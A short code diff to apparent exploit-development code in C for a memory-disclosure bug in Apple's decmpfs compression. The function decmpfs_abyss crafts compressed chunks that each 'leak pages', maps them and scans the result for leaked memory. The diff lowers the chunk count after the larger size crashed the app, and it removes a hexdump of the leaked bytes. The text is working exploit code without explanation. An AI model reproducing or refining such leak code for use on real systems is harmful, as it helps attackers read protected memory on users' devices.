@@ -2161,7 +2161,8 @@ static void decmpfs_abyss(void)
     const char *cpath = path.UTF8String;
 
     // CHUNKS 1-byte-ish stored chunks; each 64kB chunk leaks pages 1-3
-    const int CHUNKS = 32;
+    // NOTE: 32 chunks (2MB mmap) black-screened the app - reverted to 8
+    const int CHUNKS = 8;
     const size_t CHUNK = 65536, SIZE = (size_t)CHUNKS * CHUNK;
     uint32_t table = (CHUNKS + 1) * 4;
     uint8_t rsrc[4096]; memset(rsrc, 0, sizeof(rsrc));
@@ -2193,13 +2194,6 @@ static void decmpfs_abyss(void)
             t ^= m[c * CHUNK + p];
     printf("[i] abyss: touched, t=%#x scanning...\n", t);
     decmpfs_scan_leak("abyss", m, SIZE, CHUNK, CHUNK/4, CHUNK);
-    // hexdump first leaked qwords for manual inspection
-    printf("[i] abyss: sample:");
-    for (int c = 0; c < 2; c++) {
-        printf("\n  chunk%d:", c);
-        for (int i = 0; i < 64; i++) printf("%02x", m[c*CHUNK + CHUNK/4 + i]);
-    }
-    printf("\n");
     munmap(m, SIZE);
     close(mfd);
     unlink(cpath);
